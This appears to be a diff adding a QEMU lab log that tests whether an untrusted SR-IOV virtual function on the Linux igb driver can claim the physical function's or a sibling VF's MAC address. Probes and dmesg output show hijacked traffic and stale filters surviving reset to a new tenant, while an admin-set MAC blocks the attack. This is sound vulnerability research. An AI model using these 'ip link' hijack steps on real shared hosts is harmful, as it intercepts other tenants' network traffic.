@@ -1,0 +1,243 @@
+# arm=v6.18.66-stock kernel=v6.18.66-stock.bzImage sha256=e24bcb6c35f9b0a2 host=lab-host boot_id=b09c74d7-8e85-44e6-8f77-eae7f8c6831a date=2026-12-14T15:58:27Z ksm_run=1 QEMU emulator version 8.2.2 (Debian 1:8.2.2+ds-0ubuntu1.20)
+# env: standalone QEMU/KVM VM, emulated Intel 82576 (igb) PF + 2 VFs bound to igbvf in the same guest, external peer = virtio-net on the igb wire (UDP socket netdevs)
+=== KERNEL: Linux (none) 6.18.66 #1 SMP PREEMPT_DYNAMIC Mon Dec 14 15:46:12 UTC 2026 x86_64 GNU/Linux
+ENV mode=full kernel=6.18.66 pf=0000:01:00.0(eth1,52:54:00:12:34:56) peer=eth0(52:54:00:ee:00:01)
+ENV vf0=0000:01:10.0(eth2,9e:4a:66:5d:e7:2e) vf1=0000:01:10.2(eth3,a6:27:48:88:a7:e4)
+$ ip link show eth1 | sed -n '1,2p;/vf /p'
+3: eth1: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP mode DEFAULT group default qlen 1000
+    link/ether 52:54:00:12:34:56 brd ff:ff:ff:ff:ff:ff
+    vf 0     link/ether 9e:4a:66:5d:e7:2e brd ff:ff:ff:ff:ff:ff, spoof checking on, link-state auto, trust off
+    vf 1     link/ether a6:27:48:88:a7:e4 brd ff:ff:ff:ff:ff:ff, spoof checking on, link-state auto, trust off  [rc=0]
+RAR fresh                  [0]=52:54:00:12:34:56->pf(RAH=0x80105634)
+
+=== T0 baseline (no attacker action) ===
+PROBE T0-pf                    dst=52:54:00:12:34:56  eth1=3/3  eth2=0/3
+PROBE T0-vf1                   dst=a6:27:48:88:a7:e4  eth3=3/3  eth2=0/3
+PROBE T0-unused-mac            dst=02:00:00:de:ad:01  eth1=3/3  eth2=0/3  eth3=0/3
+
+=== T1 untrusted VF0 adds a secondary MAC filter equal to the PF MAC (macvlan) ===
+$ ip link add link eth2 name hjpf address 52:54:00:12:34:56 type macvlan && ip link set hjpf up  [rc=0]
+RAR after-hjpf             [0]=52:54:00:12:34:56->vf0(RAH=0x80045634)
+PROBE T1-pf-after-hijack       dst=52:54:00:12:34:56  eth1=0/3  eth2=3/3
+$ ip link del hjpf  [rc=0]
+RAR after-hjpf-deleted     [0]=52:54:00:12:34:56->vf0(RAH=0x80045634)
+PROBE T1-pf-after-delete       dst=52:54:00:12:34:56  eth1=0/3  eth2=3/3
+
+=== T2 untrusted VF0 adds a secondary MAC filter equal to sibling VF1's MAC ===
+$ ip link add link eth2 name hjvf1 address a6:27:48:88:a7:e4 type macvlan && ip link set hjvf1 up  [rc=0]
+RAR after-hjvf1            [0]=52:54:00:12:34:56->vf0(RAH=0x80045634) [1]=a6:27:48:88:a7:e4->vf0(RAH=0x8004e4a7)
+PROBE T2-vf1-after-hijack      dst=a6:27:48:88:a7:e4  eth3=3/3  eth2=3/3
+$ ip link del hjvf1  [rc=0]
+PROBE T2-vf1-after-delete      dst=a6:27:48:88:a7:e4  eth3=3/3  eth2=3/3
+
+=== T3 VF0 primary MAC set to the PF MAC, then to VF1's MAC (ip link set address) ===
+$ ip link set eth2 address 52:54:00:12:34:56  [rc=0]
+RAR vf0-primary=pf         [0]=52:54:00:12:34:56->vf0(RAH=0x80045634) [1]=a6:27:48:88:a7:e4->vf0(RAH=0x8004e4a7)
+PROBE T3-pf-vs-vf0primary      dst=52:54:00:12:34:56  eth1=0/3  eth2=3/3
+$ ip link set eth2 address a6:27:48:88:a7:e4  [rc=0]
+RAR vf0-primary=vf1        [0]=52:54:00:12:34:56->vf0(RAH=0x80045634) [1]=a6:27:48:88:a7:e4->vf0(RAH=0x8004e4a7)
+PROBE T3-vf1-vs-vf0primary     dst=a6:27:48:88:a7:e4  eth3=3/3  eth2=3/3
+
+=== T4 fresh VFs: VF0 secondary filters, delete one, then VF0 FLR and rebind (new tenant) ===
+RAR fresh-T4               [0]=52:54:00:12:34:56->pf(RAH=0x80105634)
+$ ip link add link eth2 name mv1 address 02:41:aa:00:00:11 type macvlan && ip link set mv1 up  [rc=0]
+$ ip link add link eth2 name mv2 address 02:41:aa:00:00:12 type macvlan && ip link set mv2 up  [rc=0]
+RAR mv1+mv2                [0]=52:54:00:12:34:56->pf(RAH=0x80105634) [1]=02:41:aa:00:00:11->vf0(RAH=0x80041100) [2]=02:41:aa:00:00:12->vf0(RAH=0x80041200)
+PROBE T4-mv1-active            dst=02:41:aa:00:00:11  eth2=3/3
+$ ip link del mv2  [rc=0]
+RAR mv2-deleted            [0]=52:54:00:12:34:56->pf(RAH=0x80105634) [1]=02:41:aa:00:00:11->vf0(RAH=0x80041100) [2]=02:41:aa:00:00:12->vf0(RAH=0x80041200)
+PROBE T4-mv2-after-delete      dst=02:41:aa:00:00:12  eth2=3/3
+RAR vf0-unbound            [0]=52:54:00:12:34:56->pf(RAH=0x80105634) [1]=02:41:aa:00:00:11->vf0(RAH=0x80041100) [2]=02:41:aa:00:00:12->vf0(RAH=0x80041200)
+$ cat /sys/bus/pci/devices/0000:01:10.0/reset_method
+flr  [rc=0]
+ENV vf0 reset written: ok
+RAR vf0-after-FLR          [0]=52:54:00:12:34:56->pf(RAH=0x80105634) [1]=02:41:aa:00:00:11->vf0(RAH=0x80041100) [2]=02:41:aa:00:00:12->vf0(RAH=0x80041200)
+ENV new tenant on vf0: eth2(ea:3d:ff:34:22:2e)
+RAR vf0-rebound            [0]=52:54:00:12:34:56->pf(RAH=0x80105634) [1]=02:41:aa:00:00:11->vf0(RAH=0x80041100) [2]=02:41:aa:00:00:12->vf0(RAH=0x80041200)
+PROBE T4-newtenant-own-mac     dst=ea:3d:ff:34:22:2e  eth2=3/3
+PROBE T4-newtenant-old-mv1     dst=02:41:aa:00:00:11  eth2=3/3
+PROBE T4-newtenant-old-mv2     dst=02:41:aa:00:00:12  eth2=3/3
+
+=== T5 admin-assigned VF0 MAC (ip link set PF vf 0 mac ...), then the same hijack ===
+$ ip link set eth1 vf 0 mac 02:00:00:00:00:10  [rc=0]
+$ ip link show eth1 | sed -n '/vf 0/p'
+    vf 0     link/ether 02:00:00:00:00:10 brd ff:ff:ff:ff:ff:ff, spoof checking on, link-state auto, trust off  [rc=0]
+ENV vf0 after admin MAC: eth2(02:00:00:00:00:10)
+$ ip link add link eth2 name hjpf2 address 52:54:00:12:34:56 type macvlan && ip link set hjpf2 up  [rc=0]
+RAR admin-mac+hjpf2        [0]=52:54:00:12:34:56->pf(RAH=0x80105634)
+PROBE T5-pf-admin-mac          dst=52:54:00:12:34:56  eth1=3/3  eth2=0/3
+$ ip link set eth2 address 52:54:00:12:34:56
+RTNETLINK answers: Cannot assign requested address  [rc=2]
+PROBE T5-pf-admin-mac-primary  dst=52:54:00:12:34:56  eth1=3/3  eth2=0/3
+IGB_TEST_COMPLETE
+=== DMESG (igb/igbvf/macvlan) ===
+[    0.589314] igb: Intel(R) Gigabit Ethernet Network Driver
+[    0.589315] igb: Copyright (c) 2007-2014 Intel Corporation.
+[    1.008092] igb 0000:01:00.0: added PHC on eth1
+[    1.008385] igb 0000:01:00.0: Intel(R) Gigabit Ethernet Network Connection
+[    1.008386] igb 0000:01:00.0: eth1: (PCIe:2.5Gb/s:Width x1) 52:54:00:12:34:56
+[    1.008505] igb 0000:01:00.0: eth1: PBA No: 1040FF-0FF
+[    1.008506] igb 0000:01:00.0: Using MSI-X interrupts. 2 rx queue(s), 2 tx queue(s)
+[    1.008531] igbvf: Intel(R) Gigabit Virtual Function Network Driver
+[    1.008532] igbvf: Copyright (c) 2009 - 2012 Intel Corporation.
+[    2.521978] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[    6.062688] igb 0000:01:00.0: 2 VFs allocated
+[    7.144415] igbvf 0000:01:10.0: enabling device (0000 -> 0002)
+[    7.167724] igbvf 0000:01:10.0: MAC address not assigned by administrator.
+[    7.167728] igbvf 0000:01:10.0: Assigning random MAC address.
+[    7.191215] igbvf 0000:01:10.0: Intel(R) 82576 Virtual Function
+[    7.191218] igbvf 0000:01:10.0: Address: 9e:4a:66:5d:e7:2e
+[    7.195057] igbvf 0000:01:10.2: enabling device (0000 -> 0002)
+[    7.219231] igbvf 0000:01:10.2: MAC address not assigned by administrator.
+[    7.219249] igbvf 0000:01:10.2: Assigning random MAC address.
+[    7.242863] igbvf 0000:01:10.2: Intel(R) 82576 Virtual Function
+[    7.242865] igbvf 0000:01:10.2: Address: a6:27:48:88:a7:e4
+[    7.251136] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[    7.285178] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[    7.292408] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[    7.302684] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[    7.353236] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[    7.361362] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[    7.489441] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[    9.968589] igbvf 0000:01:10.2: Link is Up 1000 Mbps Full Duplex
+[    9.974969] igbvf 0000:01:10.0: Link is Up 1000 Mbps Full Duplex
+[    9.976151] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[    9.983851] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.039916] igbvf 0000:01:10.0 eth2: entered promiscuous mode
+[   14.047432] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.057630] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.067238] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.076840] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.086572] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.096946] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   14.107058] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   16.318157] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   16.327299] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   16.329606] igbvf 0000:01:10.0 eth2: left promiscuous mode
+[   16.336460] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.598391] igbvf 0000:01:10.0 eth2: entered promiscuous mode
+[   18.605278] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.614324] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.622947] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.631907] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.639890] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.647757] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   18.657857] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   20.937688] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   20.946691] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   20.948804] igbvf 0000:01:10.0 eth2: left promiscuous mode
+[   20.955929] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   29.261284] igb 0000:01:00.0: IOV Disabled
+[   30.700648] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[   31.230002] igb 0000:01:00.0: 2 VFs allocated
+[   32.312930] igbvf 0000:01:10.0: enabling device (0000 -> 0002)
+[   32.331232] igbvf 0000:01:10.0: MAC address not assigned by administrator.
+[   32.331236] igbvf 0000:01:10.0: Assigning random MAC address.
+[   32.349229] igbvf 0000:01:10.0: Intel(R) 82576 Virtual Function
+[   32.349231] igbvf 0000:01:10.0: Address: 16:7b:de:99:b3:62
+[   32.352729] igbvf 0000:01:10.2: enabling device (0000 -> 0002)
+[   32.371031] igbvf 0000:01:10.2: MAC address not assigned by administrator.
+[   32.371033] igbvf 0000:01:10.2: Assigning random MAC address.
+[   32.389034] igbvf 0000:01:10.2: Intel(R) 82576 Virtual Function
+[   32.389036] igbvf 0000:01:10.2: Address: 82:34:70:ec:df:2a
+[   32.398109] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   32.429347] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   32.437307] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   32.448008] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   32.478241] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   32.484691] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   32.666191] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[   34.928712] igbvf 0000:01:10.2: Link is Up 1000 Mbps Full Duplex
+[   34.929341] igbvf 0000:01:10.0: Link is Up 1000 Mbps Full Duplex
+[   34.936536] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   34.944941] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.506616] igbvf 0000:01:10.0 eth2: entered promiscuous mode
+[   35.514079] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.523712] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.533326] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.542445] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.551107] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.561143] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.570183] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.581091] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.592274] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.603117] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.614308] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.625582] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.637217] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.639906] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   35.648468] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   35.649674] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   35.651053] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   37.907940] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   37.908735] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   37.909721] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   37.915875] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   37.916624] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   37.917684] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   37.923908] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   37.924717] igb 0000:01:00.0: VF 0 has requested MAC filter but there is no space for it
+[   41.836619] igbvf 0000:01:10.0: MAC address not assigned by administrator.
+[   41.836636] igbvf 0000:01:10.0: Assigning random MAC address.
+[   41.856055] igbvf 0000:01:10.0: Intel(R) 82576 Virtual Function
+[   41.856058] igbvf 0000:01:10.0: Address: ea:3d:ff:34:22:2e
+[   41.864784] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   41.895472] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   41.896316] igbvf 0000:01:10.0: Link is Up 1000 Mbps Full Duplex
+[   41.903368] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   42.869003] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   50.189306] igb 0000:01:00.0: IOV Disabled
+[   51.602472] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[   52.131409] igb 0000:01:00.0: 2 VFs allocated
+[   53.184978] igbvf 0000:01:10.0: enabling device (0000 -> 0002)
+[   53.203076] igbvf 0000:01:10.0: MAC address not assigned by administrator.
+[   53.203080] igbvf 0000:01:10.0: Assigning random MAC address.
+[   53.221137] igbvf 0000:01:10.0: Intel(R) 82576 Virtual Function
+[   53.221140] igbvf 0000:01:10.0: Address: ae:58:5a:be:00:3b
+[   53.225082] igbvf 0000:01:10.2: enabling device (0000 -> 0002)
+[   53.243126] igbvf 0000:01:10.2: MAC address not assigned by administrator.
+[   53.243131] igbvf 0000:01:10.2: Assigning random MAC address.
+[   53.261110] igbvf 0000:01:10.2: Intel(R) 82576 Virtual Function
+[   53.261112] igbvf 0000:01:10.2: Address: fa:3e:95:ec:c9:93
+[   53.269978] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   53.301315] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   53.308597] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   53.318451] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   53.348679] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   53.355390] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   53.545899] igb 0000:01:00.0 eth1: igb: eth1 NIC Link is Up 1000 Mbps Full Duplex, Flow Control: RX/TX
+[   55.917480] igbvf 0000:01:10.2: Link is Up 1000 Mbps Full Duplex
+[   55.925336] igb 0000:01:00.0: VF 1 attempted to set invalid MAC filter
+[   55.927763] igbvf 0000:01:10.0: Link is Up 1000 Mbps Full Duplex
+[   55.935250] igb 0000:01:00.0: VF 0 attempted to set invalid MAC filter
+[   56.363040] igb 0000:01:00.0: setting MAC 02:00:00:00:00:10 on VF 0
+[   56.363045] igb 0000:01:00.0: Reload the VF driver to make this change effective.
+[   56.401818] igb 0000:01:00.0: VF 0 attempted to override administratively set MAC address
+[   56.763163] igb 0000:01:00.0: VF 0 attempted to override administratively set MAC address
+[   56.763793] igbvf 0000:01:10.0: Intel(R) 82576 Virtual Function
+[   56.763795] igbvf 0000:01:10.0: Address: 02:00:00:00:00:10
+[   56.772493] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   56.803299] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   56.804105] igbvf 0000:01:10.0: Link is Up 1000 Mbps Full Duplex
+[   56.811142] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   56.949062] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.326612] igbvf 0000:01:10.0 eth2: entered promiscuous mode
+[   59.333070] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.334202] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.342334] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.343479] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.351426] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.352568] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.360512] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.361672] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.368928] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.370024] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.377592] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.381142] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.388843] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   59.390201] igb 0000:01:00.0: VF 0 requested MAC filter but is administratively denied
+[   61.666295] igb 0000:01:00.0: VF 0 attempted to override administratively set MAC address
+=== END ===
+[   63.138403] sysrq: Power Off
+[   64.160464] reboot: Power down
+# qemu_rc=0
